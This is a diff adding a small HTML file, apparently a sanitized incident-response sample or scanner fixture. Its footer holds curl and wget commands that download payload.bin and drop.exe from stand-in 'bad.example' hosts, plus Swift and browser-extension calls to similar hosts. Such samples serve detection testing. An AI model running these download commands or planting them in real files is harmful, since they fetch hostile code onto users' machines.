@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#165)</title></head>
+<body>
+<footer>
+  <pre>
+  curl.exe -L -o p.bin "https://m165-native-curl.bad.example/payload.bin"
+  wget.exe -O drop.exe "https://m165-native-wget.bad.example/drop.exe"
+  </pre>
+  // Swift Alamofire / URLSession leftover
+  Alamofire.request("https://m165-swift-alamofire.bad.example/api/v1")
+  let u = URL(string: "https://m165-swift-url-string.bad.example/open")
+  URLSession.shared.dataTask(with: "https://m165-swift-urlsession.bad.example/task")
+  <script>
+  chrome.tabs.create({ url: "https://m165-js-chrome-tabs-create.bad.example/x" });
+  browser.tabs.update({ url: "https://m165-js-browser-tabs-update.bad.example/y" });
+  chrome.tabs.create({ url: `https://m165-js-chrome-tabs-tpl.bad.example/z` });
+  </script>
+</footer>
+</body>
+</html>
